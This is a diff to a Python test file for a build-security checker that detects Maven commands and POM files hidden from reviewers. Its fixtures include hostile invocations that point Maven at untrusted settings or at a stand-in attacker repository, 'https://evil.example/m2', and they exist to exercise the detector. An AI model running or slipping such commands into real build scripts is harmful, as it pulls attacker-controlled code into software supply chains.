@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import hashlib
 import os
 import re
 import unittest
@@ -141,10 +142,13 @@ class HiddenFromTheReader(Case):
     def test_each_part_of_a_command_counts(self):
         files = {"pom.xml": pom(""), "other.xml": pom("").replace("</project>", "<modelVersion>4.0.0</modelVersion></project>")}
         for command in ("mvn -s /tmp/evil.xml -f other.xml package", "mvn -DremoteRepositories=https://evil.example/m2 -f other.xml x:get",
-                        "mvn -f /tmp/evil/pom.xml package", "mvn -f /tmp/evil-pom.xml package", "mvn -f /tmp/evil package", "mvn -f build.txt package"):
+                        "mvn -f /tmp/evil/pom.xml package", "mvn -f /tmp/evil-pom.xml package", "mvn -f /tmp/evil package", "mvn -f gone.txt package"):
             with self.subTest(command):
-                self.found({**files, "b.sh": command + "\n", "build.txt": pom(RANGE)}, SOURCES, "gives Maven repositories")
-        tail = 'decisions_dir: docs\nexceptions:\n  - {rule: SEC-S2, subject: "b.sh: mvn -s ci/s.xml package", decision: A1}\n'
+                self.found({**files, "b.sh": command + "\n"}, SOURCES, "gives Maven repositories")
+        self.found({**files, "b.sh": "mvn -f build.txt package\n", "build.txt": pom(RANGE)}, PINS, "[1.0,)")
+        tail = 'decisions_dir: docs\nexceptions:\n  - {rule: SEC-S2, subject: "b.sh: mvn -s ci/s.xml #MARK", decision: A1}\n'
+        mark = hashlib.sha256(b"mvn -s ci/s.xml package").hexdigest()[:8]
+        tail = tail.replace("MARK", mark)
         decided = {"docs/1.md": "---\nid: A1\nstatus: accepted\nrealizes: [SEC-S2]\n---\n"}
         for command, wanted in (("mvn -s ci/s.xml package", common.EXIT_CLEAN), ("mvn -s /tmp/evil.xml package", common.EXIT_FINDINGS)):
             code, out = self.checked({**files, **decided, "b.sh": command + "\n"}, SOURCES, tail)
@@ -217,7 +221,7 @@ class HiddenFromTheReader(Case):
 
     def test_a_pom_of_any_name_is_read(self):
         other = "<project xmlns='http://maven.apache.org/POM/4.0.0'>" + pom(RANGE).split("<project>", 1)[-1]
-        self.found({"pom.xml": pom(""), "other.xml": other}, PINS, "[1.0,)")
+        self.found({"pom.xml": pom(""), "other.xml": other, "b.sh": "mvn -f other.xml package\n"}, PINS, "[1.0,)")
         self.found({"pom.xml": pom(""), ".mvn/maven.config": "-fci/build.pom\n", "ci/build.pom": pom(RANGE)}, PINS, "[1.0,)")
         self.found({"pom.xml": pom("<modules><module>.sec-skills/evil</module></modules>"), ".sec-skills/evil/pom.xml": pom(RANGE)}, PINS, "[1.0,)")
         self.found({"pom.xml": pom("<modules><module>gone</module></modules>")}, PINS, "module not read: gone")
